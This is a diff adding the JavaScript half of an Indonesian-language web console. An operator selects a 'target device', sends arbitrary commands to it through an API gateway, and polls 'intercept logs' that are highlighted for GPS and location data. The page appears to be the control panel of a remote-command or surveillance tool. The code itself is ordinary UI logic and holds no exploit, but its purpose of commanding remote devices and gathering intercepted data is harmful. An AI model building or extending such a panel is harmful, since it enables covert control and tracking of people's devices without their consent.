+            document.getElementById('command-input').value = value;
+            
+            // Update teks label tombol dropdown
+            document.getElementById('custom-select-label').innerText = label;
+            
+            // Tutup menu dropdown
+            toggleCustomDropdown();
+            
+            showToast(`Preset terpilih: ${value}`, 'info');
+        }
+
+        // Send control command to specific target (Diubah menjadi GET murni)
+        async function sendCommand() {
+            if (!isLoggedIn) return;
+            if (!currentTargetId) {
+                showToast('Mohon pilih satu target device terlebih dahulu!', 'warning');
+                return;
+            }
+
+            const cmdVal = document.getElementById('command-input').value.trim();
+            if (!cmdVal) {
+                showToast('Perintah kosong tidak dapat ditransmisikan!', 'warning');
+                return;
+            }
+
+            const sendBtn = document.getElementById('send-cmd-btn');
+            const loader = document.getElementById('btn-cmd-loader');
+            const btnText = document.getElementById('btn-cmd-text');
+
+            sendBtn.disabled = true;
+            loader.classList.remove('hidden');
+            btnText.innerText = "MENTRANSMISIKAN PERINTAH...";
+
+            const target = encodeURIComponent(currentTargetId);
+            const cmd = encodeURIComponent(cmdVal);
+            
+            // Menggunakan GET Fallback
+            const queryUrl = `${apiGatewayUrl}?action=command&device=${target}&cmd=${cmd}`;
+
+            try {
+                const response = await fetchWithRetry(queryUrl);
+
+                if (response.success) {
+                    showToast('Perintah berhasil diposting ke antrian transmisi!', 'success');
+                    appendSystemLog(`[PERINTAH DIKIRIM] Sintaks: "${cmdVal}" -> Target: ${currentTargetId}`);
+                } else {
+                    showToast(`Gagal: ${response.message}`, 'error');
+                }
+            } catch (err) {
+                console.error(err);
+                showToast('Gagal mengirimkan transmisi karena kendala jaringan.', 'error');
+            } finally {
+                sendBtn.disabled = false;
+                loader.classList.add('hidden');
+                btnText.innerText = "KIRIM PERINTAH SEKARANG";
+            }
+        }
+
+        // Live Log fetcher logic
+        async function fetchLogs() {
+            if (!isLoggedIn || !currentTargetId) return;
+
+            try {
+                const response = await fetchWithRetry(`${apiGatewayUrl}?action=logs&device=${currentTargetId}`);
+                if (response.success) {
+                    renderLogs(response.data);
+                }
+            } catch (err) {
+                console.error('Logs polling error:', err);
+            }
+        }
+
+        // Render system and intercept logs in terminal style
+        function renderLogs(logs) {
+            const output = document.getElementById('logs-output');
+            
+            if (logs.length === 0) {
+                if(output.innerHTML.includes('[SYSTEM] Menunggu koneksi log...')) {
+                    output.innerHTML = `<div class="text-gray-500">[SYSTEM] Tidak ada riwayat log untuk perangkat ini.</div>`;
+                }
+                return;
+            }
+
+            output.innerHTML = '';
+            logs.forEach(log => {
+                const item = document.createElement('div');
+                item.className = 'border-b border-zinc-800 pb-1 mb-1 hover:bg-zinc-900 transition-colors duration-100';
+                
+                let payloadClass = 'text-green-400';
+                if (log.data.includes('ERR') || log.data.includes('error')) payloadClass = 'text-red-400 font-bold';
+                if (log.data.includes('CMD') || log.data.includes('PERINTAH')) payloadClass = 'text-yellow-400';
+                if (log.data.includes('GPS') || log.data.includes('lokasi')) payloadClass = 'text-cyan-300';
+
+                item.innerHTML = `
+                    <span class="text-gray-500">[${new Date(log.timestamp).toLocaleTimeString()}]</span> 
+                    <span class="${payloadClass}">${escapeHtml(log.data)}</span>
+                `;
+                output.appendChild(item);
+            });
+
+            // Autoscroll check
+            if (document.getElementById('auto-scroll-chk').checked) {
+                const container = document.getElementById('log-table-container');
+                container.scrollTop = container.scrollHeight;
+            }
+        }
+
+        function appendSystemLog(msg) {
+            const output = document.getElementById('logs-output');
+            const item = document.createElement('div');
+            item.className = 'text-yellow-400 border-b border-zinc-800 pb-1 mb-1';
+            item.innerHTML = `<span class="text-gray-500">[${new Date().toLocaleTimeString()}]</span> [WEB CONSOLE] ${msg}`;
+            output.appendChild(item);
+            
+            const container = document.getElementById('log-table-container');
+            container.scrollTop = container.scrollHeight;
+        }
+
+        function clearDisplayLogs() {
+            document.getElementById('logs-output').innerHTML = '<div class="text-gray-500">[SYSTEM] Tampilan logs berhasil direset.</div>';
+            showToast('Tampilan log dibersihkan.', 'info');
+        }
+
+        // HTML safe escaping helper
+        function escapeHtml(text) {
+            return text
+                .replace(/&/g, "&amp;")
+                .replace(/</g, "&lt;")
+                .replace(/>/g, "&gt;")
+                .replace(/"/g, "&quot;")
+                .replace(/'/g, "&#039;");
+        }
+
+        // Active background poll state manager
+        function startAppPolling() {
+            fetchDevices();
+            fetchLogs();
+
+            pollingTimer = setInterval(() => {
+                fetchDevices();
+                fetchLogs();
+            }, 4000);
+        }
+
+        function stopAppPolling() {
+            if (pollingTimer) {
+                clearInterval(pollingTimer);
+                pollingTimer = null;
+            }
+        }
+    </script>
+</body>
+</html>
